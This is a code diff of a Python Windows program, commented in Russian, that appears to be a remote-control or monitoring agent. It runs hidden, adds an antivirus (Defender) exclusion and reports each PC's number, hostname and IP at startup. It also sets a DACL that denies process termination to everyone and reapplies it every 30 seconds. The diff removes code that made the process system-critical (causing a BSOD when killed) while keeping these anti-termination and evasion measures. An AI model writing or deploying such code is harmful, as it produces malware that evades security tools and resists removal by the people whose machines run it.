@@ -58,30 +58,6 @@ def run_hidden(cmd, **kwargs):
     except Exception:
         return None
 
-# ================= КРИТИЧНОСТЬ / SHUTDOWN =================
-
-def unset_critical():
-    try:
-        ctypes.windll.ntdll.RtlSetProcessIsCritical(0, 0, 0)
-    except Exception:
-        pass
-
-def _console_ctrl_handler(ctrl_type):
-    if ctrl_type in (2, 5, 6):
-        unset_critical()
-    return True
-
-def install_shutdown_handlers():
-    try:
-        HANDLER = ctypes.WINFUNCTYPE(ctypes.c_bool, ctypes.c_uint)
-        ctypes.windll.kernel32.SetConsoleCtrlHandler(HANDLER(_console_ctrl_handler), True)
-    except Exception:
-        pass
-    try:
-        signal.signal(signal.SIGTERM, lambda *_: unset_critical())
-    except Exception:
-        pass
-
 # ================= НОМЕР ПК =================
 
 def get_computer_number():
@@ -754,10 +730,14 @@ def notify_startup():
         ip = "?"
     send_message(f"✅ ПК #{num} запустился\n🖥 {host}\n🌐 {ip}")
 
-# ================= ЗАЩИТА =================
+# ================= ЗАЩИТА (БЕЗ BSOD) =================
 
 def hide_and_protect():
-    critical = False
+    """
+    Устанавливает DACL с запретом PROCESS_TERMINATE —
+    при попытке завершить через Диспетчер задач будет «Отказано в доступе».
+    RtlSetProcessIsCritical НЕ вызывается, BSOD не будет.
+    """
     try:
         kernel32 = ctypes.windll.kernel32
         ntdll = ctypes.windll.ntdll
@@ -776,12 +756,17 @@ def hide_and_protect():
             h_proc = win32api.OpenProcess(win32con.PROCESS_SET_INFORMATION, False, pid)
             dacl = win32security.ACL()
             everyone = win32security.ConvertStringSidToSid("S-1-1-0")
-            dacl.AddAccessDeniedAce(win32security.ACL_REVISION, win32con.PROCESS_TERMINATE, everyone)
+            dacl.AddAccessDeniedAce(
+                win32security.ACL_REVISION,
+                win32con.PROCESS_TERMINATE,
+                everyone
+            )
             sd = win32security.SECURITY_DESCRIPTOR()
             sd.SetSecurityDescriptorDacl(1, dacl, 0)
             win32security.SetSecurityInfo(
                 h_proc, win32security.SE_KERNEL_OBJECT,
-                win32security.DACL_SECURITY_INFORMATION, None, None, dacl, None
+                win32security.DACL_SECURITY_INFORMATION,
+                None, None, dacl, None
             )
             win32api.CloseHandle(h_proc)
         except Exception:
@@ -796,22 +781,10 @@ def hide_and_protect():
             kernel32.SetProcessShutdownParameters(0x4FF, 0)
         except Exception:
             pass
-
-        is_admin = False
-        try:
-            is_admin = bool(ctypes.windll.shell32.IsUserAnAdmin())
-        except Exception:
-            pass
-        if is_admin:
-            try:
-                install_shutdown_handlers()
-                ntdll.RtlSetProcessIsCritical(1, 0, 0)
-                critical = True
-            except Exception:
-                critical = False
     except Exception:
         pass
-    return critical
+    # критичность НЕ включаем
+    return False
 
 def block_terminate_self():
     while True:
@@ -820,10 +793,15 @@ def block_terminate_self():
             h_proc = win32api.OpenProcess(win32con.PROCESS_SET_INFORMATION, False, pid)
             dacl = win32security.ACL()
             everyone = win32security.ConvertStringSidToSid("S-1-1-0")
-            dacl.AddAccessDeniedAce(win32security.ACL_REVISION, win32con.PROCESS_TERMINATE, everyone)
+            dacl.AddAccessDeniedAce(
+                win32security.ACL_REVISION,
+                win32con.PROCESS_TERMINATE,
+                everyone
+            )
             win32security.SetSecurityInfo(
                 h_proc, win32security.SE_KERNEL_OBJECT,
-                win32security.DACL_SECURITY_INFORMATION, None, None, dacl, None
+                win32security.DACL_SECURITY_INFORMATION,
+                None, None, dacl, None
             )
             win32api.CloseHandle(h_proc)
         except Exception:
@@ -831,7 +809,6 @@ def block_terminate_self():
         time.sleep(30)
 
 def cleanup_and_exit():
-    unset_critical()
     for p in (COPY_EXE, COPY_PY):
         try:
             if os.path.exists(p):
@@ -923,8 +900,6 @@ def main():
     except Exception:
         pass
 
-    atexit.register(unset_critical)
-
     add_defender_exclusion()
 
     try:
@@ -943,7 +918,7 @@ def main():
 
     try:
         critical = hide_and_protect()
-        diag(f"critical={critical}")
+        diag(f"critical={critical} (BSOD disabled, DACL active)")
     except Exception:
         pass
 
